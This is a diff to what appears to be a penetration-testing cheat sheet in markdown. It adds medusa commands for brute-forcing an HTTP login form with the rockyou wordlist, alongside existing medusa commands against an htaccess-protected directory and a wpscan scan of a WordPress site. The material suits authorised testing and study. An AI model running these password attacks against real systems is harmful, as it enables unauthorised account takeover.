@@ -5,6 +5,17 @@
 Attack on htaccess protected web directory
 * `medusa -h victim-ip -u admin -P password-file.txt -M http -m DIR:/admin -T 10`
 
+## HTTP Password form Brute force 
+* https://www.aldeid.com/wiki/Medusa
+* `$ medusa \`
+*  `-h victim-ip \`
+*  `-u admin \`
+*  `-P /usr/share/wordlists/rockyou.txt \`
+*  `-M web-form \`
+*  `-m FORM:"admin/test.php" \`
+*  `-m DENY-SIGNAL:"ACCESS DENIED" \`
+*  `-m FORM-DATA:"post?u=&p=&Login=Login"`
+
 ## Wordpress scan
 Do 'non-intrusive' checks ...
 * `wpscan -u http://victim-ip`
